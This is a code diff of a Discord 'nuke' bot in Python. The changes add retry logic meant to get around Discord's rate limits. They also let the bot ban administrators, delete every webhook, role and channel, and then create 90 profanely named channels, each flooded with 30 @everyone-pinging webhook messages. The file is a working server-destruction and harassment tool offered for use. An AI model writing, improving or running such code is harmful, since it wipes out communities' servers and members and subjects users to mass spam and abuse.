@@ -1,33 +1,79 @@
 import os
 import asyncio
+import time
+from collections import defaultdict
 import discord
 from discord import app_commands
 from discord.ext import commands
 
-class SafeExecutor:
-    def __init__(self):
-        self.wait_until = 0.0
+class GhostGuard:
+    def __init__(self, per_route: int = 5):
+        self.per_route = per_route
+        self._locks: dict[str, asyncio.Semaphore] = defaultdict(lambda: asyncio.Semaphore(per_route))
+        self._global_until = 0.0
+        self._glock = asyncio.Lock()
 
-    async def run(self, coro_func):
-        now = asyncio.get_event_loop().time()
-        if self.wait_until > now:
-            await asyncio.sleep(self.wait_until - now)
+    async def _wait_global(self):
+        async with self._glock:
+            now = time.monotonic()
+            if self._global_until > now:
+                await asyncio.sleep(self._global_until - now)
 
-        try:
-            return await coro_func()
-        except discord.HTTPException as e:
-            if e.status == 429:
-                retry_after = getattr(e, 'retry_after', 1.0)
-                self.wait_until = asyncio.get_event_loop().time() + retry_after
-                await asyncio.sleep(retry_after + 0.5)
-                return await coro_func()
-            raise e
+    async def trip_global(self, seconds: float):
+        async with self._glock:
+            self._global_until = max(self._global_until, time.monotonic() + seconds)
 
-EXEC = SafeExecutor()
+    async def run(self, route: str, coro_factory, *, retries: int = 6):
+        sem = self._locks[route]
+        for attempt in range(retries):
+            await self._wait_global()
+            async with sem:
+                try:
+                    return await coro_factory()
+                except discord.HTTPException as e:
+                    if e.status == 429:
+                        retry_after = getattr(e, "retry_after", None) or 1.0
+                        if getattr(e, "is_global", False):
+                            await self.trip_global(retry_after)
+                        await asyncio.sleep(retry_after + 0.1 * attempt)
+                        continue
+                    if e.status in (500, 502, 503, 504):
+                        await asyncio.sleep(0.5 * (attempt + 1))
+                        continue
+                    raise
+                except (discord.Forbidden, discord.NotFound):
+                    raise
+        raise RuntimeError(f"route {route} exhausted retries")
+
+GUARD = GhostGuard(per_route=5)
+
+# --- YOUR EXACT TEXT & ART ---
+DEFAULT_SPAM = """|| @everyone @here || 
+⢠⣤⣤⠀⠀⠀⠀⠀⢠⣤⣤⠀⠀⢠⣤⣤⣤⣤⣤⣤⣤⣀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⢸⣿⣿⠀⠀⠀⠀⠀⢸⣿⣿⠀⠀⠰⣿⣿⡟⠛⠛⠛⢿⣿⣷⡄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⢸⣿⣿⠀⠀⠀⠀⠀⢸⣿⣿⠀⠀⠸⣿⣿⡇⠀⠀⠀⠀⣿⣿⣧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⢸⣿⣿⠀⠀⠀⠀⠀⢸⣿⣿⠀⠀⢘⣿⣿⡇⠀⠀⣀⣠⣿⣿⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⢸⣿⣿⡄⠀⠀⠀⠀⣼⣿⡿⠀⠀⢨⣿⣿⣿⣿⣿⣿⣿⡿⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⢻⣿⣿⣦⣤⣤⣾⣿⣿⠃⠀⠀⠰⣿⣿⡇⠀⠀⠙⣿⣿⣦⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠉⠛⠛⠿⣟⣛⣋⠀⠀⠀⠀⠘⠛⠛⠃⠀⠀⠀⠈⠛⠛⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⢀⣤⣶⣿⣿⣿⣶⣶⣤⡀⠀⠀⠀⠀⠀⣰⣶⣶⣦⠀⠀⠀⠀⠐⣶⣶⣆⠀⠀⠀⠀⢠⣶⣶⠆
+⠀⠀⣴⣿⣿⠟⠉⠉⠉⠉⠻⠟⠁⠀⠀⠀⠀⣰⣿⡿⢿⣿⣆⠀⠀⠀⠀⠘⢿⣿⣦⠀⠀⣠⣿⣿⠃⠀
+⠀⢸⣿⣿⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢰⣿⣿⠃⠈⣿⣿⡆⠀⠀⠀⠀⠈⢿⣿⣷⣰⣿⡿⠁⠀⠀
+⠀⢸⣿⣿⡆⠀⠀⠀⠀⠀⣿⣿⡇⠀⠀⢠⣿⣿⣃⣀⣀⣸⣿⣿⡆⠀⠀⠀⠀⠀⠻⣿⣿⡟⠁⠀⠀⠀
+⠀⠀⢻⣿⣿⡄⠀⠀⠀⠀⣿⣿⡇⠀⢠⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡄⠀⠀⠀⠀⠀⣿⣿⡇⠀⠀⠀⠀
+⠀⠀⠈⠻⢿⣿⣿⣶⣾⣿⣿⡿⠇⠀⣼⣿⡟⠀⠀⠀⠀⠀⠀⢻⣿⣷⡀⠀⠀⠀⠀⣿⣿⡇⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⠀⠀⠀⠈⠉⠉⠁⠀⠀⠀⠀⠀⠀⠈⠉⠉⠁⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀"""
 
 class NukeModal(discord.ui.Modal, title="Confirm Nuke"):
     confirm = discord.ui.TextInput(label="Type YES", placeholder="YES", required=True, max_length=3)
     ban = discord.ui.TextInput(label="Ban members? (yes/no)", placeholder="yes", required=True, max_length=3)
+    custom_msg = discord.ui.TextInput(
+        label="Custom Spam Message (Leave blank for default)",
+        placeholder="Type your spam text here...",
+        required=False,
+        style=discord.TextStyle.paragraph,
+        max_length=2000
+    )
 
     def __init__(self, bot):
         super().__init__()
@@ -39,7 +85,11 @@ class NukeModal(discord.ui.Modal, title="Confirm Nuke"):
         
         await interaction.response.defer()
         ban_enabled = self.ban.value.lower() == "yes"
-        await self.bot.run_nuke(interaction, ban_enabled)
+        
+        # Use custom text if provided, else fallback to default ASCII art
+        spam_text = self.custom_msg.value if self.custom_msg.value.strip() else DEFAULT_SPAM
+        
+        await self.bot.run_nuke(interaction, ban_enabled, spam_text)
 
 class NukeStartView(discord.ui.View):
     def __init__(self, bot, author):
@@ -65,80 +115,98 @@ class NukeBot(commands.Bot):
     async def on_ready(self):
         print(f"LOGGED IN AS {self.user}")
 
-    async def run_nuke(self, interaction: discord.Interaction, ban_enabled: bool):
+    async def run_nuke(self, interaction: discord.Interaction, ban_enabled: bool, spam_text: str):
         guild = interaction.guild
         author_id = interaction.user.id
         bot_id = self.user.id
         owner_id = guild.owner_id
 
-        counts = {"banned": 0, "channels": 0, "roles": 0, "created": 0}
+        await interaction.channel.send(embed=discord.Embed(description="☢️ **NUKE INITIATED**", color=discord.Color.orange()))
 
-        # 1. BAN MEMBERS (Semaphore 10 - The Magic Number)
+        counts = {"banned": 0, "channels": 0, "roles": 0, "created": 0}
+        errors = []
+
+        # 1. BAN MEMBERS
         if ban_enabled:
-            targets = [m for m in list(guild.members) if m.id not in (bot_id, author_id, owner_id) and not m.bot and not m.guild_permissions.administrator]
-            
-            sem = asyncio.Semaphore(10) 
+            targets = [m for m in list(guild.members) if m.id not in (bot_id, author_id, owner_id) and not m.bot]
+            sem = asyncio.Semaphore(15)
             async def do_ban(m: discord.Member):
                 async with sem:
                     try:
-                        await EXEC.run(lambda: m.ban(reason="Nuked."))
+                        await GUARD.run(f"ban:{guild.id}", lambda: m.ban(reason="Nuked."))
                         counts["banned"] += 1
-                    except:
-                        pass
+                    except Exception as e:
+                        errors.append(str(e))
             await asyncio.gather(*(do_ban(m) for m in targets))
 
-        # 2. DELETE ROLES (Semaphore 5)
-        roles = [r for r in guild.roles if not r.is_default() and not r.managed and r < guild.me.top_role]
-        role_sem = asyncio.Semaphore(5)
-        async def kill_role(r: discord.Role):
-            async with role_sem:
+        # 2. DELETE WEBHOOKS
+        try:
+            hooks = await GUARD.run(f"webhooks:{guild.id}", lambda: guild.fetch_webhooks())
+            async def kill_hook(wh):
                 try:
-                    await EXEC.run(lambda: r.delete(reason="Nuked."))
+                    await GUARD.run(f"hook:{wh.id}", lambda: wh.delete(reason="Nuked."))
+                except: pass
+            await asyncio.gather(*(kill_hook(w) for w in hooks))
+        except: pass
+
+        # 3. DELETE ROLES
+        roles = [r for r in guild.roles if not r.is_default() and not r.managed]
+        sem_r = asyncio.Semaphore(10)
+        async def kill_role(r):
+            async with sem_r:
+                try:
+                    await GUARD.run(f"role:{guild.id}", lambda: r.delete(reason="Nuked."))
                     counts["roles"] += 1
-                except:
-                    pass
+                except: pass
         await asyncio.gather(*(kill_role(r) for r in roles))
 
-        # 3. DELETE CHANNELS (Semaphore 5)
+        # 4. DELETE CHANNELS
         channels = list(guild.channels)
-        del_sem = asyncio.Semaphore(5)
-        async def kill_channel(ch: discord.abc.GuildChannel):
-            async with del_sem:
+        sem_c = asyncio.Semaphore(10)
+        async def kill_channel(ch):
+            async with sem_c:
                 try:
-                    await EXEC.run(lambda: ch.delete(reason="Nuked."))
+                    await GUARD.run(f"channel:{ch.id}", lambda: ch.delete(reason="Nuked."))
                     counts["channels"] += 1
-                except:
-                    pass
+                except: pass
         await asyncio.gather(*(kill_channel(c) for c in channels))
 
-        # 4. SPAM CHANNELS (Batches of 10)
-        spam_text = "@everyone **NUKED**"
-        
+        # 5. THE BIG SPAM
         async def create_and_spam(_i: int):
             try:
-                channel = await EXEC.run(lambda: guild.create_text_channel(name="nuked-by-vanta"))
-                webhook = await EXEC.run(lambda: channel.create_webhook(name="Vanta"))
-                for _ in range(3):
-                    await webhook.send(spam_text, allowed_mentions=discord.AllowedMentions(everyone=True))
+                # Channel Name
+                ch = await GUARD.run(f"create:{guild.id}", lambda: guild.create_text_channel(name="𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", reason="Nuked."))
+                
+                # Webhook Name
+                wh = await GUARD.run(f"wh_create:{ch.id}", lambda: ch.create_webhook(name="𝐘𝐎𝐔 𝐓𝐇𝐈𝐍𝐊 𝐘𝐎𝐔 𝐀𝐑𝐄 𝐒𝐀𝐅𝐄?"))
+                
+                # Spam 30 messages per channel via webhook
+                for _ in range(30):
+                    try:
+                        await wh.send(spam_text, allowed_mentions=discord.AllowedMentions(everyone=True))
+                    except:
+                        pass
                 counts["created"] += 1
-            except:
+            except Exception:
                 pass
 
-        # Process 40 channels in batches of 10 so we don't hit the global limit
-        for i in range(0, 40, 10):
-            await asyncio.gather(*(create_and_spam(j) for j in range(i, i + 10)))
-            await asyncio.sleep(1.0) # Small breath between batches
+        # Fire 90 channels
+        await asyncio.gather(*(create_and_spam(i) for i in range(90)), return_exceptions=True)
 
-        # 5. SEND REPORT
+        # 6. REPORT
         embed = discord.Embed(
             title="☢️ COMPLETE",
-            description=f"**Banned:** {counts['banned']}\n**Deleted:** {counts['channels']} ch · {counts['roles']} roles\n**Created:** {counts['created']} ch",
+            description=f"**banned:** {counts['banned']}\n**deleted:** {counts['channels']} ch · {counts['roles']} roles\n**created:** {counts['created']} channels\n**by:** {interaction.user.mention}",
             color=discord.Color.red()
         )
-        try:
-            await interaction.channel.send(embed=embed)
-        except:
-            pass
+        if errors:
+            embed.add_field(name="⚠️ errors", value="\n".join(errors[:3]), inline=False)
+            
+        target = next((c for c in guild.channels if isinstance(c, discord.TextChannel) and c.permissions_for(guild.me).send_messages), None)
+        if target:
+            try:
+                await target.send(embed=embed)
+            except: pass
 
 bot = NukeBot()
 
